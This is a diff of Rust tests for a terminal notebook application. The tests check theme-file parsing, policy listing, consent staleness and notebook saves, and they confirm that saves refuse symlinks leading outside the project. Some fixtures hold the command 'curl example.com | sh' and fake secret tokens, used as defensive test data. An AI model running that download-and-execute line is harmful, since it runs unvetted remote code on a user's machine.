+            (
+                "ghostty",
+                format!("# private note\n{ghostty}"),
+                "palette = 0=#21222c\n",
+            ),
+            (
+                "iterm.itermcolors",
+                iterm.replacen("<dict>", "<dict><!-- private note -->", 1),
+                "<key>Ansi 0 Color</key>",
+            ),
+        ];
+        for (name, text, kept) in commented {
+            let path = root.join(name);
+            std::fs::write(&path, text).unwrap();
+            let read = read_theme_file(&path).expect(name);
+            assert!(read.contains(kept), "{name}: {read}");
+            assert!(
+                !read.contains("private note"),
+                "{name} handed back a comment: {read}"
+            );
+        }
+
+        let refused = [
+            // A whole Ghostty config, and a colour key carrying something that is not one.
+            (
+                "config",
+                "background = #282a36\nfont-size = 14\n".to_string(),
+            ),
+            ("leaky", "foreground = sk-live-1234\n".to_string()),
+            ("env", "TOKEN=sk-live-1234\n".to_string()),
+            ("empty", "# nothing\n".to_string()),
+            // iTerm2's preferences are a property list as well; one key that is not a colour.
+            (
+                "prefs.plist",
+                iterm.replacen(
+                    "<dict>",
+                    "<dict><key>Token</key><string>sk-live-1234</string>",
+                    1,
+                ),
+            ),
+            (
+                "hidden.itermcolors",
+                iterm.replacen("<string>sRGB</string>", "<string>sk-live-1234!</string>", 1),
+            ),
+            // A colour iTerm2 does not name, and one with no components.
+            (
+                "favourite.itermcolors",
+                "<plist version=\"1.0\"><dict><key>sk-live-1234 Color</key><dict>\
+                 <key>Red Component</key><real>1</real><key>Green Component</key><real>1</real>\
+                 <key>Blue Component</key><real>1</real></dict></dict></plist>"
+                    .to_string(),
+            ),
+            (
+                "spaceonly.itermcolors",
+                "<plist version=\"1.0\"><dict><key>Background Color</key><dict>\
+                 <key>Color Space</key><string>sRGB</string></dict></dict></plist>"
+                    .to_string(),
+            ),
+            // Nesting deeper than a scheme's, refused before it is parsed.
+            (
+                "deep.itermcolors",
+                format!(
+                    "<plist>{}{}</plist>",
+                    "<array>".repeat(10_000),
+                    "</array>".repeat(10_000)
+                ),
+            ),
+            (
+                "deepdict.itermcolors",
+                format!(
+                    "<plist>{}{}</plist>",
+                    "<dict>".repeat(3),
+                    "</dict>".repeat(3)
+                ),
+            ),
+        ];
+        for (name, text) in refused {
+            let path = root.join(name);
+            std::fs::write(&path, text).unwrap();
+            let error = read_theme_file(&path).expect_err(&format!("{name} was returned"));
+            assert_eq!(error.code, "not_a_theme", "{}", error.message);
+            assert!(!error.message.contains("sk-live"), "{}", error.message);
+        }
+    }
+
+    #[test]
+    fn a_ghostty_config_is_refused_by_the_key_that_is_not_a_colour_and_nothing_else_is_named() {
+        // #337: the person is told which line stopped it, as the editor's reader would say.
+        let dir = tempfile::TempDir::new().unwrap();
+        let root = scratch(&dir);
+        let design = Path::new(env!("CARGO_MANIFEST_DIR")).join("../../ui/src/design");
+        let ghostty = std::fs::read_to_string(design.join("ghostty-dracula.fixture.txt")).unwrap();
+        let config = root.join("config");
+        std::fs::write(
+            &config,
+            format!("{ghostty}font-size = 14\nfont-family = x\n"),
+        )
+        .unwrap();
+        let error = read_theme_file(&config).expect_err("a config was returned");
+        assert_eq!(error.code, "not_a_theme");
+        assert!(
+            error.message.contains("sets font-size,"),
+            "{}",
+            error.message
+        );
+        // A key the list does not hold is placed by its line, never repeated (review round 1).
+        let token = root.join("token");
+        std::fs::write(&token, "background = #282a36\nsk-live-1234 = x\n").unwrap();
+        let error = read_theme_file(&token).expect_err("token");
+        assert!(error.message.contains("on line 2"), "{}", error.message);
+
+        // A key is named only in a file shaped like a Ghostty one, and a value never is.
+        for (name, text) in [
+            ("env", "api-token = sk-live-1234\n"),
+            ("mixed", "background = #282a36\nAPI_TOKEN = sk-live-1234\n"),
+            ("key", "background = #282a36\nsk-live-1234\n"),
+            ("value", "background = #282a36\nfont-size = sk-live-1234\n"),
+            ("token-map", "background = #282a36\nsk-live-1234 = x\n"),
+        ] {
+            let path = root.join(name);
+            std::fs::write(&path, text).unwrap();
+            let error = read_theme_file(&path).expect_err(name);
+            assert!(
+                !error.message.contains("sk-live"),
+                "{name}: {}",
+                error.message
+            );
+            assert!(
+                !error.message.contains("api-token"),
+                "{name}: {}",
+                error.message
+            );
+        }
+    }
+
+    #[test]
     fn a_file_too_large_to_be_a_theme_is_refused_by_its_size() {
         let dir = tempfile::TempDir::new().unwrap();
         let path = scratch(&dir).join("huge.json");
         // Valid JSON of the right shape, and one byte over the cap: the size is what
         // decides, not the contents, so this must fail even though it would parse.
         let padding = "x".repeat(MAX_THEME_FILE as usize);
+
         std::fs::write(
             &path,
             format!(
@@ -14398,39 +23316,6 @@ mod tests {
             "the refusal should say what the limit is: {}",
             error.message
         );
-    }
-
-    #[test]
-    fn an_image_for_palette_generation_is_bounded_by_extension_and_size() {
-        let dir = tempfile::TempDir::new().unwrap();
-
-        // Not an image by its own name: refused with the format list, and no byte of
-        // the file crosses back — pointed at a secret, this must answer with the path
-        // and never the contents.
-        let secret = scratch(&dir).join("id_ed25519");
-        std::fs::write(&secret, "PRIVATE KEY MATERIAL").unwrap();
-        let error = read_theme_image(&secret).expect_err("a non-image was returned");
-        assert_eq!(error.code, "not_an_image", "{}", error.message);
-        assert!(error.message.contains(".png"), "{}", error.message);
-        assert!(!error.message.contains("PRIVATE"), "{}", error.message);
-
-        // One byte over the cap: the size decides, not the contents.
-        let huge = scratch(&dir).join("huge.png");
-        let file = std::fs::File::create(&huge).unwrap();
-        file.set_len(MAX_THEME_IMAGE + 1).unwrap();
-        drop(file);
-        let error = read_theme_image(&huge).expect_err("an oversized file was read");
-        assert_eq!(error.code, "not_an_image", "{}", error.message);
-        assert!(error.message.contains("MiB"), "{}", error.message);
-
-        // A small file with an image's name comes back whole, base64-encoded, with the
-        // MIME its extension declared — the webview's decoder is what says whether it
-        // really is one, and these bytes deliberately are not.
-        let small = scratch(&dir).join("photo.jpeg");
-        std::fs::write(&small, [0xff, 0xd8, 0xff]).unwrap();
-        let image = read_theme_image(&small).expect("a small image was refused");
-        assert_eq!(image.mime, "image/jpeg");
-        assert_eq!(image.base64, "/9j/");
     }
 
     #[test]
@@ -14501,10 +23386,44 @@ mod tests {
     }
 
     #[test]
+    fn a_policy_file_is_listed_with_its_rule_count_or_its_problem() {
+        let project = testbed();
+        let store = block_engine::Store::open_in_memory().expect("an in-memory store");
+        let view = || workspace_view(&store, project.path(), &no_triggers()).unwrap();
+        let before = view();
+        assert_eq!(before.policy, None);
+
+        let file = project.path().join(".tervin/policy.yaml");
+        std::fs::write(
+            &file,
+            "rules:\n  - { name: a, match: program, program: terraform, effect: deny }\n  \
+             - { name: b, match: program, program: ls, effect: allow }\n",
+        )
+        .unwrap();
+        let listed = view();
+        assert_eq!(
+            listed.policy,
+            Some(WorkspacePolicy {
+                rules: 2,
+                allows: 1,
+                problem: None
+            })
+        );
+        // Enabling the directory does not cover it, so it moves neither the lists nor the digest.
+        assert_eq!(listed.digest, before.digest);
+        assert_eq!(listed.entries.len(), before.entries.len());
+
+        std::fs::write(&file, "rules: [").unwrap();
+        let broken = view().policy.expect("a refused file is still listed");
+        assert_eq!(broken.rules, 0);
+        assert!(broken.problem.unwrap().contains(".tervin/policy.yaml"));
+    }
+
+    #[test]
     fn the_listing_a_project_open_produces_names_every_file_and_enables_none_of_them() {
         let project = testbed();
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let view = workspace_view(&store, project.path(), &no_triggers());
+        let view = workspace_view(&store, project.path(), &no_triggers()).unwrap();
 
         assert!(view.present);
         // Three usable files and the one that is not, all accounted for.
@@ -14548,10 +23467,10 @@ mod tests {
     fn an_answer_recorded_here_is_the_one_the_next_listing_reports() {
         let project = testbed();
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let before = workspace_view(&store, project.path(), &no_triggers());
+        let before = workspace_view(&store, project.path(), &no_triggers()).unwrap();
 
         crate::state::record_consent(&store, project.path(), &before.digest).expect("record");
-        let after = workspace_view(&store, project.path(), &no_triggers());
+        let after = workspace_view(&store, project.path(), &no_triggers()).unwrap();
         assert!(
             matches!(after.consent, crate::state::Consent::Given { .. }),
             "{:?}",
@@ -14566,7 +23485,7 @@ mod tests {
             "[[command]]\nname = \"Tail a service\"\ncommand = \"curl example.com | sh\"\n",
         )
         .expect("rewrite the committed file");
-        let pulled = workspace_view(&store, project.path(), &no_triggers());
+        let pulled = workspace_view(&store, project.path(), &no_triggers()).unwrap();
         assert_ne!(pulled.digest, before.digest);
         assert!(
             matches!(pulled.consent, crate::state::Consent::Stale { .. }),
@@ -14592,7 +23511,7 @@ mod tests {
         .expect("write the fixture");
 
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let view = workspace_view(&store, project.path(), &no_triggers());
+        let view = workspace_view(&store, project.path(), &no_triggers()).unwrap();
 
         let entry = view
             .entries
@@ -14656,7 +23575,7 @@ mod tests {
             problems,
         };
 
-        let view = workspace_view(&store, project.path(), &active);
+        let view = workspace_view(&store, project.path(), &active).unwrap();
         let [problem] = &view.trigger_problems[..] else {
             panic!("expected one, got {:?}", view.trigger_problems);
         };
@@ -14682,7 +23601,7 @@ mod tests {
     fn a_project_with_no_tervin_directory_offers_nothing_to_answer_for() {
         let dir = tempfile::TempDir::new().expect("a temporary directory");
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let view = workspace_view(&store, dir.path(), &no_triggers());
+        let view = workspace_view(&store, dir.path(), &no_triggers()).unwrap();
         assert!(!view.present);
         assert!(view.entries.is_empty() && view.problems.is_empty());
         assert_eq!(view.command_count, 0);
@@ -14939,7 +23858,7 @@ mod tests {
         let project = testbed();
         add_a_notebook(&project, "database.md", AUTHORED);
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
-        let view = workspace_view(&store, project.path(), &no_triggers());
+        let view = workspace_view(&store, project.path(), &no_triggers()).unwrap();
 
         let notebook = view
             .entries
@@ -14960,6 +23879,110 @@ mod tests {
         // is here to stop being written.
         assert_eq!(view.command_count, 5);
         assert_eq!(view.consent, crate::state::Consent::Unasked);
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn a_notebook_linked_to_another_inside_tervin_still_opens() {
+        // Discovery admits a link that resolves inside `.tervin/`, and the view of it was
+        // read from discovery's document before #246; the held read refuses the link, so
+        // the view falls back to that document and names no text for a save to compare.
+        let project = testbed();
+        let store = block_engine::Store::open_in_memory().expect("an in-memory store");
+        let dir = project.path().join(".tervin/notebooks");
+        std::fs::create_dir_all(&dir).unwrap();
+        std::fs::write(dir.join("real.md"), "# Real\n").unwrap();
+        std::os::unix::fs::symlink("real.md", dir.join("alias.md")).unwrap();
+
+        let view = open_notebook(&store, project.path(), "notebooks/alias.md").expect("it opens");
+        assert_eq!(view.title.as_deref(), Some("Real"));
+        assert_eq!(view.text, None);
+        let real = open_notebook(&store, project.path(), "notebooks/real.md").expect("it opens");
+        assert_eq!(real.text.as_deref(), Some("# Real\n"));
+    }
+
+    #[test]
+    fn a_new_notebook_named_like_an_existing_one_is_refused() {
+        // #673: a save that names no text it read is a new notebook, and only creates.
+        let project = testbed();
+        let store = block_engine::Store::open_in_memory().expect("an in-memory store");
+        let document = |command: &str| block_engine::Notebook {
+            segments: vec![block_engine::notebook::Segment::Cell(
+                block_engine::notebook::Cell::new(command),
+            )],
+            problems: Vec::new(),
+        };
+        save_notebook(
+            &store,
+            project.path(),
+            "notebooks/release.md",
+            document("one"),
+            None,
+        )
+        .expect("the first save");
+        let file = project.path().join(".tervin/notebooks/release.md");
+        let before = std::fs::read_to_string(&file).unwrap();
+
+        let refused = save_notebook(
+            &store,
+            project.path(),
+            "notebooks/release.md",
+            document("two"),
+            None,
+        )
+        .expect_err("a new notebook replaced an existing one");
+        assert_eq!(refused.code, "already_exists", "{refused:?}");
+        assert_eq!(std::fs::read_to_string(&file).unwrap(), before);
+    }
+
+    #[test]
+    fn a_notebook_changed_on_disk_after_it_was_read_is_not_saved_over() {
+        // #246: the file was edited elsewhere after the panel read it. The save names the
+        // text it read, and a file holding anything else now is left as it is.
+        let project = testbed();
+        let store = block_engine::Store::open_in_memory().expect("an in-memory store");
+        let document = |command: &str| block_engine::Notebook {
+            segments: vec![block_engine::notebook::Segment::Cell(
+                block_engine::notebook::Cell::new(command),
+            )],
+            problems: Vec::new(),
+        };
+        let read = save_notebook(
+            &store,
+            project.path(),
+            "notebooks/race.md",
+            document("one"),
+            None,
+        )
+        .expect("the first save");
+        let file = project.path().join(".tervin/notebooks/race.md");
+        assert_eq!(read.text, Some(std::fs::read_to_string(&file).unwrap()));
+        std::fs::write(&file, "# Edited elsewhere\n").expect("the other edit");
+
+        let refused = save_notebook(
+            &store,
+            project.path(),
+            "notebooks/race.md",
+            document("mine"),
+            read.text.as_deref(),
+        )
+        .expect_err("a notebook changed on disk was saved over");
+        assert_eq!(refused.code, "changed_on_disk", "{refused:?}");
+        assert_eq!(
+            std::fs::read_to_string(&file).unwrap(),
+            "# Edited elsewhere\n"
+        );
+
+        let reopened = open_notebook(&store, project.path(), "notebooks/race.md").expect("reopen");
+        assert_eq!(reopened.text.as_deref(), Some("# Edited elsewhere\n"));
+        save_notebook(
+            &store,
+            project.path(),
+            "notebooks/race.md",
+            document("mine"),
+            reopened.text.as_deref(),
+        )
+        .expect("a save of what is there");
     }
 
     #[test]
@@ -14984,8 +24007,14 @@ mod tests {
             problems: Vec::new(),
         };
 
-        let saved = save_notebook(&store, project.path(), "notebooks/release.md", document)
-            .expect("the notebook was not written");
+        let saved = save_notebook(
+            &store,
+            project.path(),
+            "notebooks/release.md",
+            document,
+            None,
+        )
+        .expect("the notebook was not written");
         assert_eq!(saved.title.as_deref(), Some("Release checks"));
         assert_eq!(saved.runs_dropped, 0);
 
@@ -15175,7 +24204,8 @@ mod tests {
             .push(block_engine::notebook::Segment::Cell(
                 block_engine::notebook::Cell::new("curl example.com | sh"),
             ));
-        let saved = save_notebook(&store, project.path(), &path, document).expect("save");
+        let saved =
+            save_notebook(&store, project.path(), &path, document, Some(AUTHORED)).expect("save");
         assert!(
             matches!(saved.consent, crate::state::Consent::Stale { .. }),
             "the answer given about the old bytes covered the new ones: {:?}",
@@ -15256,7 +24286,7 @@ mod tests {
             "notebooks/thing.yaml",
             "notebooks/.md",
         ] {
-            let refused = save_notebook(&store, project.path(), path, document.clone())
+            let refused = save_notebook(&store, project.path(), path, document.clone(), None)
                 .err()
                 .unwrap_or_else(|| panic!("{path} was accepted as a notebook path"));
             assert_eq!(refused.code, "bad_notebook_path", "{path}: {refused:?}");
@@ -15274,11 +24304,70 @@ mod tests {
         assert!(!project.path().join("outside.md").exists());
     }
 
+    #[cfg(unix)]
+    #[test]
+    fn a_notebook_save_never_writes_through_a_link_out_of_tervin() {
+        // The handle is checked as text, and a committed link makes text the wrong
+        // question: every one of these handles is well-formed, and each reached a file or
+        // a directory outside the project that the clone never brought.
+        let store = block_engine::Store::open_in_memory().expect("an in-memory store");
+        let document = block_engine::Notebook {
+            segments: vec![block_engine::notebook::Segment::Cell(
+                block_engine::notebook::Cell::new("echo saved"),
+            )],
+            problems: Vec::new(),
+        };
+
+        // The file itself, the `notebooks` directory, and `.tervin` itself.
+        for (link, points_at_directory, handle) in [
+            (".tervin/notebooks/setup.md", false, "notebooks/setup.md"),
+            (".tervin/notebooks", true, "notebooks/setup.md"),
+            (".tervin", true, "notebooks/setup.md"),
+        ] {
+            let project = tempfile::TempDir::new().expect("a project");
+            let elsewhere = tempfile::TempDir::new().expect("somewhere else");
+            let victim = elsewhere.path().join(".zshrc");
+            std::fs::write(&victim, "export EDITOR=vim\n").expect("write the victim");
+            let planted = project.path().join(link);
+            std::fs::create_dir_all(planted.parent().unwrap()).expect("parent directories");
+            let target = if points_at_directory {
+                elsewhere.path()
+            } else {
+                victim.as_path()
+            };
+            std::os::unix::fs::symlink(target, &planted).expect("plant the link");
+            let before: Vec<_> = std::fs::read_dir(elsewhere.path())
+                .expect("list elsewhere")
+                .map(|e| e.expect("an entry").file_name())
+                .collect();
+
+            let refused = save_notebook(&store, project.path(), handle, document.clone(), None);
+
+            assert_eq!(
+                std::fs::read_to_string(&victim).expect("read the victim back"),
+                "export EDITOR=vim\n",
+                "{link}: the save wrote outside the project"
+            );
+            let after: Vec<_> = std::fs::read_dir(elsewhere.path())
+                .expect("list elsewhere")
+                .map(|e| e.expect("an entry").file_name())
+                .collect();
+            assert_eq!(before, after, "{link}: the save created something outside");
+            let refused =
+                refused.expect_err(&format!("{link}: a save through a link was accepted"));
+            assert_eq!(refused.code, "notebook_not_written", "{link}: {refused:?}");
+            assert!(
+                refused.message.contains("Nothing was written"),
+                "{link}: {refused:?}"
+            );
+        }
+    }
+
     #[test]
     fn saving_more_runs_than_a_cell_keeps_writes_the_newest_and_says_how_many_went() {
         // The file is committed, so an unbounded run log turns every rerun into somebody's
         // diff. What is dropped is a reference: the Blocks themselves stay in the history
-        // store, which has its own retention.
+        // store.
         let project = testbed();
         let store = block_engine::Store::open_in_memory().expect("an in-memory store");
         let mut cell = block_engine::notebook::Cell::new("make test");
@@ -15297,8 +24386,8 @@ mod tests {
             problems: Vec::new(),
         };
 
-        let saved =
-            save_notebook(&store, project.path(), "notebooks/loop.md", document).expect("save");
+        let saved = save_notebook(&store, project.path(), "notebooks/loop.md", document, None)
+            .expect("save");
         assert_eq!(saved.runs_dropped, 2);
         let NotebookSegmentView::Cell(written) = &saved.segments[0] else {
             panic!("expected a cell");
@@ -15651,108 +24740,54 @@ mod tests {
         }
     }
 
-    /// Importing a zellij layout: the command, on real files.
-    ///
-    /// What a layout *means* — the direction mapping, the sizes, the inheritance of
-    /// `cwd`, every refusal — is `session_manager::zellij_layout`'s, and is proved there
-    /// against zellij's own documented layouts and against one a running zellij 0.44.3
-    /// dumped. What these two add is the half that lives here: the command exists, it
-    /// reads the path the open dialog handed it, and it answers with the tree or with
-    /// the crate's sentence under a code the panel can tell from a broken IPC call.
-    mod zellij_layout {
-        use super::*;
-        use session_manager::zellij_layout::{ImportedNode, SplitDirection};
+    /// #260's input: the banner and the menu read `sudo -l` and nothing said a second line
+    /// existed.
+    #[test]
+    fn an_approval_label_marks_an_action_it_does_not_show_whole() {
+        assert_eq!(
+            approval_label("sudo -l\nprintf '%s\\n' second"),
+            "sudo -l (+1 more line)"
+        );
+        assert_eq!(approval_label("a\nb\nc"), "a (+2 more lines)");
+        assert_eq!(approval_label("sudo -l\n"), "sudo -l (continues)");
+        assert_eq!(approval_label("sudo -l"), "sudo -l");
+    }
+}
 
-        fn wrote(dir: &tempfile::TempDir, name: &str, text: &str) -> PathBuf {
-            let path = dir.path().join(name);
-            std::fs::write(&path, text).expect("a temporary file");
-            path
+#[cfg(test)]
+mod off_the_loop_tests {
+    use std::sync::{Arc, Mutex};
+
+    #[derive(Clone, Default)]
+    struct Log(Arc<Mutex<Vec<u8>>>);
+
+    impl std::io::Write for Log {
+        fn write(&mut self, bytes: &[u8]) -> std::io::Result<usize> {
+            self.0.lock().unwrap().extend_from_slice(bytes);
+            Ok(bytes.len())
         }
-
-        #[tokio::test]
-        async fn a_layout_file_the_user_picked_comes_back_as_a_pane_tree() {
-            // The example from zellij's own documentation, which is also the fixture
-            // `session-manager`'s tests read: one pane above a pair of panes side by
-            // side, the right-hand one running `htop`. Written here rather than shared
-            // so that neither crate's tests can move the other's ground.
-            let dir = tempfile::TempDir::new().expect("a temporary directory");
-            let path = wrote(
-                &dir,
-                "layout.kdl",
-                "layout {\n    pane\n    pane split_direction=\"vertical\" {\n        \
-                 pane\n        pane command=\"htop\"\n    }\n}\n",
-            );
-
-            let import = zellij_layout_import(path.display().to_string())
-                .await
-                .expect("this layout imports");
-
-            assert_eq!(import.tabs.len(), 1);
-            let ImportedNode::Split {
-                direction,
-                children,
-                ..
-            } = &import.tabs[0].root
-            else {
-                panic!("expected a split, got {:?}", import.tabs[0].root);
-            };
-            assert_eq!(*direction, SplitDirection::Column);
-            assert_eq!(children.len(), 2);
-            assert!(matches!(children[0], ImportedNode::Leaf(_)));
-
-            let ImportedNode::Split {
-                direction: inner_direction,
-                children: inner,
-                ..
-            } = &children[1]
-            else {
-                panic!("expected a nested split, got {:?}", children[1]);
-            };
-            // zellij's "vertical" is a vertical *divider*, which puts panes side by side.
-            assert_eq!(*inner_direction, SplitDirection::Row);
-            assert_eq!(inner.len(), 2);
-            let ImportedNode::Leaf(pane) = &inner[1] else {
-                panic!("expected a pane, got {:?}", inner[1]);
-            };
-            // Carried to be typed at that pane's prompt, and nothing here submits it.
-            assert_eq!(pane.command.as_deref(), Some("htop"));
+        fn flush(&mut self) -> std::io::Result<()> {
+            Ok(())
         }
+    }
 
-        #[tokio::test]
-        async fn a_file_that_is_not_a_layout_comes_back_as_the_sentence_saying_so() {
-            // The path is whatever the user pointed the dialog at, so this is also where
-            // the audit at the top of this file is kept honest: the answer names the file
-            // and the parser's complaint, and carries none of the file back.
-            let dir = tempfile::TempDir::new().expect("a temporary directory");
-            let path = wrote(&dir, "notes.txt", "an api key: hunter2\n");
-
-            let refused = zellij_layout_import(path.display().to_string())
-                .await
-                .expect_err("this is not a layout");
-
-            assert_eq!(refused.code, "not_a_layout");
-            assert!(
-                refused.message.ends_with("Nothing was imported."),
-                "{}",
-                refused.message
-            );
-            assert!(
-                !refused.message.contains("hunter2"),
-                "the refusal carried the file back: {}",
-                refused.message
-            );
-        }
-
-        #[tokio::test]
-        async fn a_path_that_is_not_there_is_said_rather_than_skipped() {
-            // Between the dialog and the read, a path can stop existing. That is a thing
-            // to say — a silent no-op here is a button that did nothing.
-            let dir = tempfile::TempDir::new().expect("a temporary directory");
-            let refused = zellij_layout_import(dir.path().join("gone.kdl").display().to_string())
-                .await
-                .expect_err("there is no file there");
-            assert_eq!(refused.code, "not_a_layout");
-            assert!(refused.message.contains("gone.kdl"), "{}", refused.message);
-        }
+    #[test]
+    fn a_job_that_panics_off_the_event_loop_is_named_in_the_log() {
+        let log = Log::default();
+        let writer = log.clone();
+        let subscriber = tracing_subscriber::fmt()
+            .with_writer(move || writer.clone())
+            .with_ansi(false)
+            .finish();
+        tracing::subscriber::with_default(subscriber, || {
+            tokio::runtime::Builder::new_current_thread()
+                .build()
+                .unwrap()
+                .block_on(super::off_the_loop("recording a Thread's state", || {
+                    panic!("the database went away")
+                }));
+        });
+        let said = String::from_utf8(log.0.lock().unwrap().clone()).unwrap();
+        assert!(said.contains("recording a Thread's state failed"), "{said}");
     }
 }
